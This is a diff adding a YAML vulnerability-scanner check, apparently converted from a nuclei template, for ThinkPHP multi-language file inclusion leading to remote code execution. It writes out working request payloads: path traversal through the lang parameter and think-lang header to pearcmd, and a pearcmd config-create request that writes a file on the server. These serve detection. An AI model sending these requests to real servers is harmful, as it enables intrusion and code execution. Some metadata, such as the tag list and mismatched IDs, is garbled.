@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-3928'
+Name: 'ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/?lang=../../../../../usr/local/php/pearcmd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: GET
+    Url: '/'
+    Headers: |-
+      think-lang: ../../../../../usr/local/php/pearcmd
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: GET
+    Url: '/?+config-create+/&lang=../../../../../../../../../../../usr/local/lib/php/pearcmd&/safedog()+{{rand_base(10)}}.log'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      think_lang=..%2F..%2F..%2F..%2F
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      CONFIGURATION
+      Successfully created
+    Logic: or
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-2289），请求与匹配规则由 nuclei 模板归一化转换：请求序列 3 步，匹配规则 2 条。标签：c,n,v,d,,,c,n,v
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-2289）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102289
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+    Description: |
+      【语料描述】ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-2289），请求与匹配规则由 nuclei 模板归一化转换：请求序列 3 步，匹配规则 2 条。标签：c,n,v,d,,,c,n,v
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-2289）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+    Description: |
+      [Corpus] ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE) (xsssql aid-2289). Converted from a nuclei-format POC attached to the article; 3 normalized request step(s) and 2 matcher rule(s). Tags: c,n,v,d,,,c,n,v.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
